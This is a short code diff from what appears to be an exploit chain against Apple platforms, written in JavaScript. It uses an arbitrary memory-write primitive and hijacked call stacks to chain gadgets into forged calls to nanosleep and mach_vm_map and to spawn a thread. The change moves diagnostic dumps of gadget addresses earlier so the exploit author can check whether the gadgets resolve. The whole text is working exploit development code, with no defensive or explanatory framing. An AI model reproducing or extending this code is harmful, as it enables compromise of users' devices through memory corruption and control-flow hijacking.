@@ -904,12 +904,13 @@
     tcall_adjust_control_stack(control_stack);
     tcall_init_call(control_stack);
     uwrite64(_marker_surface + 0x3F28n, 0x5350330000000000n); // "SP3\0" — init_call done
-    // Diagnostics: write stack addresses to verify they're valid
-    uwrite64(_marker_surface + 0x3F40n, control_stack.bottom);
-    uwrite64(_marker_surface + 0x3F48n, control_stack.top);
-    uwrite64(_marker_surface + 0x3F50n, control_stack.current);
-    uwrite64(_marker_surface + 0x3F58n, data_stack.bottom);
-    uwrite64(_marker_surface + 0x3F5Cn, data_stack.current);
+    // Dump tcall gadgets BEFORE tcall_insert_call (to diagnose if gadgets are 0)
+    uwrite64(_marker_surface + 0x3F40n, tcall_RLG);
+    uwrite64(_marker_surface + 0x3F48n, tcall_CRLG);
+    uwrite64(_marker_surface + 0x3F50n, tcall_CSSG);
+    uwrite64(_marker_surface + 0x3F58n, tcall_DSSG);
+    uwrite64(_marker_surface + 0x3F60n, tcall_X0LG);
+    uwrite64(_marker_surface + 0x3F30n, tcall_DG);
     // Call 1: nanosleep(500us) — brief delay before OVERWRITE
     tcall_insert_call(control_stack, data_stack, false, NANOSLEEP,
       rqtp, 0n, 0n, 0n, 0n, 0n, 0n, 0n
@@ -933,14 +934,6 @@
       0n                                    // x7: copy
     );
     uwrite64(_marker_surface + 0x3F28n, 0x5350350000000000n); // "SP5\0" — mach_vm_map inserted
-    // Write tcall_DG and other gadget values for diagnostics
-    uwrite64(_marker_surface + 0x3F30n, tcall_DG);
-    // Write key gadgets to verify they're non-zero
-    uwrite64(_marker_surface + 0x3F40n, tcall_RLG);
-    uwrite64(_marker_surface + 0x3F48n, tcall_CRLG);
-    uwrite64(_marker_surface + 0x3F50n, tcall_CSSG);
-    uwrite64(_marker_surface + 0x3F58n, tcall_DSSG);
-    uwrite64(_marker_surface + 0x3F5Cn, tcall_X0LG);
     let thread = tcall_create_thread(attr);
     uwrite64(_marker_surface + 0x3F28n, 0x5350360000000000n); // "SP6\0" — thread created
     return thread;
